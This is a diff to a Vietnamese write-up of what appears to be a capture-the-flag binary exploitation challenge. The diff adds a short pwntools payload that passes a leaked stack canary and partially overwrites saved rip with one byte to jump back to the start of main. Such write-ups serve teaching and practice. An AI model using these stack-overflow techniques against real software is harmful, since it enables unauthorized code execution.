@@ -100,7 +100,14 @@ Tại saved rip chứa địa chỉ tiếp theo thực thi tại `main+14`. Chư
 
 `main` và `main+14` chỉ khác nhau byte cuối. Nếu thay đổi byte cuối thành lại a2 thì có thể cho chương trình quay lại đầu hàm `main`.
 
-
-
+- Script:
+  
+```py
+payload=b'A'*0x18
+payload+=p64(canary)    #bypass canary
+payload+=b'A'*8         
+payload+=b'\xa2'        #saved rip overwrite
+p.sendafter(b'>',payload)
+```
 
 
